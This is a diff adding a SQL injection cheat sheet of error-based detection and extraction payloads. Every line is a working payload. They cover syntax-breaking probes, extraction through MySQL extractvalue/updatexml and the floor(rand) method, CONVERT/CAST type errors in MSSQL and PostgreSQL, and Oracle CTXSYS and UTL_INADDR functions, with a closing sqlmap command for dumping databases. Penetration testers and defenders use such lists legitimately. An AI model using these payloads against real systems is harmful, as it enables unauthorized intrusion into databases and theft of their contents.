@@ -1,0 +1,35 @@
+# SQL injection — error-based detection & extraction.
+# Step 1: break the query to force an error (confirms injection).
+# Step 2 (if errors are shown): use DB-specific functions to extract data in the error text.
+
+## --- detection: break the syntax ---
+'
+"
+`
+')
+")
+';
+'-- -
+' AND 1=CONVERT(int,@@version)-- -
+
+## --- MySQL error-based extraction (extractvalue / updatexml) ---
+' AND extractvalue(1,concat(0x7e,version()))-- -
+' AND extractvalue(1,concat(0x7e,(SELECT database())))-- -
+' AND updatexml(1,concat(0x7e,(SELECT user())),1)-- -
+' AND (SELECT 1 FROM(SELECT count(*),concat(version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -
+
+## --- MSSQL error-based (convert forces type error with data) ---
+' AND 1=CONVERT(int,(SELECT @@version))-- -
+' AND 1=CONVERT(int,(SELECT db_name()))-- -
+' AND 1=CAST((SELECT TOP 1 name FROM sysobjects) AS int)-- -
+
+## --- PostgreSQL error-based (cast) ---
+' AND 1=CAST(version() AS int)-- -
+' AND 1=CAST((SELECT current_database()) AS int)-- -
+
+## --- Oracle error-based ---
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE rownum=1))-- -
+' AND 1=UTL_INADDR.get_host_name((SELECT user FROM dual))-- -
+
+# After confirming, switch to sqlmap for full extraction:
+#   sqlmap -r request.txt -p PARAM --batch --dbs
